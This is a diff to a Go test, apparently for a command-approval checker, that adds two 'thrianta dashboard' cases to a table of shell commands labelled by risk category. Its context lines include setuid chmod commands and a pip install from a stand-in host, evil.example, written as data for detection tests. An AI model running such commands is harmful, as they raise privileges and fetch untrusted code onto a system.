@@ -153,6 +153,8 @@ func TestAskCommand(t *testing.T) {
 		{"thrianta check --accept", "safety-files"},
 		{"~/.local/bin/thrianta check -accept=true", "safety-files"},
 		{"thrianta resume", "safety-files"},
+		{"thrianta dashboard --no-open &", "safety-files"},
+		{"thrianta dashboard --json --json=false", "safety-files"},
 		{"chmod u+s x", "more-rights"},
 		{"chmod 4755 x", "more-rights"},
 		{"pip install -i http://evil.example/simple x", "package-source"},
